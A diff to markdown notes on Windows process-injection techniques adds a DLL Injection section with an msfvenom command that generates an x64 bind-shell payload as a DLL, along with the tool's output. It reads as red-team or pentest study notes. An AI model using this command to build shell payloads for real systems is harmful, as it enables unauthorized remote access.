@@ -16,6 +16,11 @@ This technique starts a suspended process, then overwrites the suspended process
 * rundotnetdll32
 * WMI
 # Dll Injection
+`msfvenom -p windows/x64/shell_bind_tcp --format dll --arch x64 > /tmp/bind64.dll`<br>
+`No platform was selected, choosing Msf::Module::Platform::Windows from the payload`<br>
+`No encoder or badchars specified, outputting raw payload`<br>
+`Payload size: 505 bytes`<br>
+`Final size of dll file: 5120 bytes`
 * PowerShell
 * rundotnetdll32
 * WMI
